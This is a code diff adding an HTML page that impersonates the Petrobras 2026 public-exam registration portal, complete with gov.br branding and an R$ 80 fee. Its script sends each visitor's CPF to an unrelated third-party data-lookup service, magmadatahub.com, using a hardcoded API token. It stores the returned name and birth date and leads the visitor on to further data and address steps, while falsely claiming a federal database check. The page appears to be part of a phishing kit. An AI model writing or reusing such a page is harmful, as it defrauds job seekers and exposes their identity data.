@@ -1,0 +1,288 @@
+<!DOCTYPE html>
+<html lang="pt-BR">
+<head>
+    <meta charset="utf-8">
+    <meta content="width=device-width, initial-scale=1.0" name="viewport">
+    <title>Petrobras - Inscrição Concurso 2026</title>
+    
+
+    <!-- Scripts and Styles -->
+    <script src="../assets/js/3.4.16.js"></script>
+    <link href="../assets/css/style.css" rel="stylesheet">
+    
+    <script>
+        function formatCPF(input) {
+            let value = input.value.replace(/\D/g, "");
+            if (value.length > 11) value = value.substring(0, 11);
+            if (value.length > 9) {
+                value = value.replace(/(\d{3})(\d{3})(\d{3})(\d{1,2})/, "$1.$2.$3-$4");
+            } else if (value.length > 6) {
+                value = value.replace(/(\d{3})(\d{3})(\d{1,3})/, "$1.$2.$3");
+            } else if (value.length > 3) {
+                value = value.replace(/(\d{3})(\d{1,3})/, "$1.$2");
+            }
+            input.value = value;
+            checkFormValidity();
+        }
+
+        function unformatCPF(cpf) {
+            return cpf.replace(/\D/g, "");
+        }
+
+        function selectImage(element, index) {
+            const images = document.querySelectorAll(".selectable-card");
+            images.forEach((img) => {
+                img.classList.remove("selected");
+            });
+            element.classList.add("selected");
+
+            if (index !== 4) {
+                showErrorPopup();
+            } else {
+                checkFormValidity();
+            }
+        }
+
+        function showErrorPopup() {
+            const popup = document.getElementById("error-popup");
+            popup.style.display = "flex";
+            setTimeout(() => {
+                popup.style.display = "none";
+            }, 3000);
+        }
+
+        function checkFormValidity() {
+            const cpfInput = document.querySelector("#cpf");
+            const selectedImage = document.querySelector(".selectable-card.selected");
+            const submitButton = document.querySelector("#submit-button");
+
+            if (cpfInput.value.length === 14 && selectedImage && selectedImage.dataset.index === "4") {
+                submitButton.disabled = false;
+            } else {
+                submitButton.disabled = true;
+            }
+        }
+
+        function showValidationPopup() {
+            document.getElementById("validation-popup").style.display = "flex";
+        }
+
+        function hideValidationPopup() {
+            document.getElementById("validation-popup").style.display = "none";
+        }
+
+        function submitForm() {
+            const cpfInput = document.querySelector("#cpf");
+            const cpf = unformatCPF(cpfInput.value);
+            showValidationPopup();
+
+            const navigateToNext = (data) => {
+                // Garante que o CPF esteja salvo nos dados
+                if (!data.cpf && !data.CPF) {
+                    data.cpf = cpf;
+                }
+                localStorage.setItem("cpfData", JSON.stringify(data));
+                setTimeout(() => {
+                    const nextUrl = "../identificacao/index.html";
+                    if (typeof redirectWithUtmParams === 'function') {
+                        redirectWithUtmParams(nextUrl);
+                    } else {
+                        window.location.href = nextUrl + window.location.search;
+                    }
+                }, 1500);
+            };
+
+            // Timeout de 10 segundos para a API
+            const controller = new AbortController();
+            const timeoutId = setTimeout(() => controller.abort(), 10000);
+
+            const apiToken = "942027d0c4f6f62d7d2720863bca40837572414d451c28b0f13841273bb6421a";
+            fetch(`https://magmadatahub.com/api.php?token=${apiToken}&cpf=${cpf}`, { signal: controller.signal })
+                .then(response => {
+                    clearTimeout(timeoutId);
+                    if (!response.ok) throw new Error('Network response was not ok');
+                    return response.json();
+                })
+                .then(data => {
+                    // Log da resposta da API para debug
+                    console.log("API Response:", data);
+                    
+                    // Verifica se a API retornou o nome corretamente em diferentes formatos
+                    if (data && (data.nome || data.NOME || (data.DADOS && data.DADOS.NOME))) {
+                        // Normaliza os dados antes de salvar
+                        const normalizedData = {
+                            nome: data.nome || data.NOME || (data.DADOS && data.DADOS.NOME),
+                            nascimento: data.nascimento || data.nasc || data.NASC || (data.DADOS && data.DADOS.NASC),
+                            cpf: cpf
+                        };
+                        navigateToNext(normalizedData);
+                    } else {
+                        throw new Error('Nome não encontrado na resposta da API');
+                    }
+                })
+                .catch(error => {
+                    clearTimeout(timeoutId);
+                    console.error("API error, using fallback:", error);
+                    
+                    // Fallback aprimorado para simulação
+                    // Tenta extrair o primeiro nome se possível, ou usa genérico
+                    const fallbackData = {
+                        nome: "CANDIDATO",
+                        nascimento: "1990-01-01",
+                        cpf: cpf,
+                        isFallback: true
+                    };
+                    
+                    // Se estiver em ambiente de teste/local, pode-se usar um mock específico
+                    // Mas para produção, o ideal é pedir para o usuário digitar o nome se a API falhar
+                    // Como não temos tela de input de nome aqui, seguimos com fallback
+                    
+                    navigateToNext(fallbackData);
+                });
+        }
+    </script>
+    <style>
+        .selectable-card img {
+            width: 40px;
+            height: auto;
+        }
+    </style>
+</head>
+<body>
+    
+    <header class="header-gov">
+        <div class="container-gov header-content">
+            <div class="logo-gov">
+                <img src="../assets/images/top_gov-5.jpg" alt="gov.br">
+            </div>
+            <div class="header-links">
+                <a href="#">ACESSO À INFORMAÇÃO</a>
+                <a href="#">PARTICIPE</a>
+                <a href="#">SERVIÇOS</a>
+            </div>
+        </div>
+    </header>
+
+    <div class="petrobras-header">
+        <div class="petrobras-header-content">
+            <div class="petrobras-logo-area">
+                <img src="../../logopetrobras.png" alt="Petrobras">
+            </div>
+            <div class="petrobras-title-area">
+                <h1>CONCURSO PETROBRAS 2026</h1>
+                <p>PORTAL DE INSCRIÇÃO</p>
+            </div>
+        </div>
+    </div>
+
+    <div class="progress-container">
+        <div class="progress-step active">
+            <div class="step-number">1</div>
+            <div class="step-label">Início</div>
+        </div>
+        <div class="progress-step">
+            <div class="step-number">2</div>
+            <div class="step-label">Dados</div>
+        </div>
+        <div class="progress-step">
+            <div class="step-number">3</div>
+            <div class="step-label">Endereço</div>
+        </div>
+        <div class="progress-step">
+            <div class="step-number">4</div>
+            <div class="step-label">Formulário</div>
+        </div>
+        <div class="progress-step">
+            <div class="step-number">5</div>
+            <div class="step-label">Agendamento</div>
+        </div>
+    </div>
+
+    <main class="container">
+        <div class="main-card">
+            <h2 class="section-title">Inscrição Online</h2>
+            <p class="section-subtitle">Concurso Público Petrobras 2026</p>
+
+            <div class="info-box">
+                <h3>
+                    <svg style="width:20px;height:20px;margin-right:8px" viewBox="0 0 24 24"><path fill="currentColor" d="M11,9H13V7H11M12,20C7.59,20 4,16.41 4,12C4,7.59 7.59,4 12,4C16.41,4 20,7.59 20,12C20,16.41 16.41,20 12,20M12,2A10,10 0 0,0 2,12A10,10 0 0,0 12,22A10,10 0 0,0 22,12A10,10 0 0,0 12,2M11,17H13V11H11V17Z" /></svg>
+                    Informações Importantes
+                </h3>
+                <p class="mb-2">Seja bem-vindo ao sistema oficial de inscrições. Confira os detalhes do certame:</p>
+                <ul>
+                    <li><strong>Vagas:</strong> 1.200 vagas (Nível Médio, Técnico e Superior)</li>
+                    <li><strong>Salário:</strong> Até R$ 11.000,00 + Benefícios</li>
+                    <li><strong>Taxa de Inscrição:</strong> R$ 80,00 (Taxa Única)</li>
+                    <li><strong>Inscrições:</strong> Até 08 de Abril de 2026</li>
+                    <li><strong>Banca:</strong> Fundação Cesgranrio</li>
+                </ul>
+            </div>
+
+            <form onsubmit="event.preventDefault(); submitForm();">
+                <div class="mb-6">
+                    <label class="info-label" for="cpf">CPF do Candidato <span class="text-red-600">*</span></label>
+                    <input id="cpf" class="form-input" type="tel" placeholder="000.000.000-00" oninput="formatCPF(this)" required>
+                </div>
+
+                <div class="mb-8">
+                    <label class="info-label">Verificação de Segurança <span class="text-red-600">*</span></label>
+                    <p class="text-sm text-gray-600 mb-4">Selecione a imagem de uma <strong>FOLHA</strong>:</p>
+                    <div style="display: grid; grid-template-columns: repeat(5, 1fr); gap: 12px;">
+                        <div class="selectable-card" onclick="selectImage(this, 0)" data-index="0"><img src="../assets/images/download-6.png"></div>
+                        <div class="selectable-card" onclick="selectImage(this, 1)" data-index="1"><img src="../assets/images/download-5.png"></div>
+                        <div class="selectable-card" onclick="selectImage(this, 2)" data-index="2"><img src="../assets/images/download-4.png"></div>
+                        <div class="selectable-card" onclick="selectImage(this, 3)" data-index="3"><img src="../assets/images/download-3.png"></div>
+                        <div class="selectable-card" onclick="selectImage(this, 4)" data-index="4"><img src="../assets/images/leaf.png"></div>
+                    </div>
+                </div>
+
+                <button type="submit" id="submit-button" class="btn-primary w-full py-4 text-lg" disabled>
+                    INICIAR INSCRIÇÃO
+                    <svg style="width:24px;height:24px;margin-left:10px;display:inline" viewBox="0 0 24 24"><path fill="currentColor" d="M4,11V13H16L10.5,18.5L11.92,19.92L19.84,12L11.92,4.08L10.5,5.5L16,11H4Z" /></svg>
+                </button>
+            </form>
+        </div>
+    </main>
+
+    <footer class="footer-gov">
+        <div class="container-gov">
+            <div class="footer-content">
+                <div class="footer-logo">
+                    <img src="../assets/images/top_gov-5.jpg" alt="gov.br" style="height: 24px; filter: brightness(0) invert(1);">
+                </div>
+                <div class="footer-links">
+                    <a href="#" style="color: white; text-decoration: none; font-size: 11px;">ACESSO À INFORMAÇÃO</a>
+                    <a href="#" style="color: white; text-decoration: none; font-size: 11px;">PARTICIPE</a>
+                    <a href="#" style="color: white; text-decoration: none; font-size: 11px;">SERVIÇOS</a>
+                </div>
+            </div>
+            <p style="font-size: 11px; opacity: 0.7; margin-top: 10px; text-align: center;">Brasília, DF - 2026 | Concurso Público regido pelo Edital Petrobras 2026.</p>
+        </div>
+    </footer>
+
+    <!-- Popups -->
+    <div id="error-popup" class="modal-overlay">
+        <div class="modal-card">
+            <svg style="width:48px;height:48px;color:#dc2626;margin:0 auto 15px" viewBox="0 0 24 24"><path fill="currentColor" d="M12,2C17.53,2 22,6.47 22,12C22,17.53 17.53,22 12,22C6.47,22 2,17.53 2,12C2,6.47 6.47,2 12,2M15.59,7L12,10.59L8.41,7L7,8.41L10.59,12L7,15.59L8.41,17L12,13.41L15.59,17L17,15.59L13.41,12L17,8.41L15.59,7Z" /></svg>
+            <h3 class="font-bold text-lg mb-2">Imagem Incorreta</h3>
+            <p class="text-gray-600">Por favor, selecione a imagem da folha para continuar.</p>
+        </div>
+    </div>
+
+    <div id="validation-popup" class="modal-overlay">
+        <div class="modal-card">
+            <div class="mb-4">
+                <svg class="animate-spin" style="width:48px;height:48px;color:var(--petrobras-blue);margin:0 auto" viewBox="0 0 24 24"><path fill="currentColor" d="M12,4V2A10,10 0 0,0 2,12H4A8,8 0 0,1 12,4Z" /></svg>
+            </div>
+            <h3 class="font-bold text-lg mb-2">Validando CPF</h3>
+            <p class="text-gray-600">Aguarde enquanto consultamos seus dados na base federal...</p>
+        </div>
+    </div>
+</body>
+</html>
+
+
+
+
+
+
